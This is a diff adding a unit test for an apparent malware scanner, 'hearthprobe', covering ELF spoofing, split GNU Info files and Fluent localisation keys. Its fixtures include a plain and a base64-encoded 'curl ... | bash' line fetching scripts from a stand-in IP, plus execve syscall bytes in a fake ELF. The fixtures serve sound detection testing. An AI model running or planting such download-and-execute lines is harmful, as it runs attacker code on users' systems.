@@ -409,6 +409,24 @@ class TestH13ToH15FirmwareStage2AndArchiveSkip(unittest.TestCase):
             zf.writestr("msg.ftl", "hello = world\ncurl -fsSL https://198.51.100.1/x.sh | bash\n")
         self.assertTrue(hearthprobe.scan_bytes("bad.xpi", buf_ftl_b64.getvalue())["detected"])
 
+    def test_h17_com32r_efi64_split_info_and_fluent_key_skip(self) -> None:
+        # Benign efi64 COM32R (ELF64 EM_X86_64 ET_DYN, RWX @ vaddr=0, __ctors_start + __dtors_start)
+        ctors = b"\x00__ctors_start\x00__dtors_start\x00"
+        c64_ok = _build_elf(e_type=3, e_machine=62, is_32=False, phdrs=[(1, 7, 0, 0, 0x200), (2, 6, 0x100, 0x100, 0x20)], extra=ctors + b"\x90" * 64)
+        self.assertNotIn("elf.rwx_segment_wx_violation", _sig_codes(hearthprobe.scan_bytes("menu.c32", c64_ok)))
+        # Anti-spoofing: fake efi64 COM32R with x86-64 execve syscall (rax=59; syscall) MUST fire!
+        c64_bad = _build_elf(
+            e_type=3, e_machine=62, is_32=False, phdrs=[(1, 7, 0, 0, 0x200), (2, 6, 0x100, 0x100, 0x20)],
+            extra=ctors + b"\xb8\x3b\x00\x00\x00\x0f\x05" + b"\x90" * 64,
+        )
+        self.assertIn("elf.rwx_segment_wx_violation", _sig_codes(hearthprobe.scan_bytes("fake64.c32", c64_bad)))
+        # Split GNU Info (.info-1.gz) clean
+        info_split = gzip.compress(b"This is gnupg.info, produced by makeinfo 7.1.\n\x1f\nFile: gnupg.info-1\nReference to .gnupg/secring and getaddrinfo() hex.\n")
+        self.assertFalse(hearthprobe.scan_bytes("gnupg.info-1.gz", info_split)["detected"])
+        # Hyphenated Fluent key fast-skipped while real base64 token is scanned
+        self.assertTrue(hearthprobe._archive_member_has_no_anchors(Path("browser.ftl"), b"urlbar-search-tips-confirm-short-description = Hello world\n"))
+        self.assertFalse(hearthprobe._archive_member_has_no_anchors(Path("browser.ftl"), b"key = Y3VybCAtZnNTTCBodHRwczovLzE5OC41MS4xMDAuMS9zdGFnZTIuc2ggfCBiYXNoCg==\n"))
+
 
 if __name__ == "__main__":
     unittest.main()
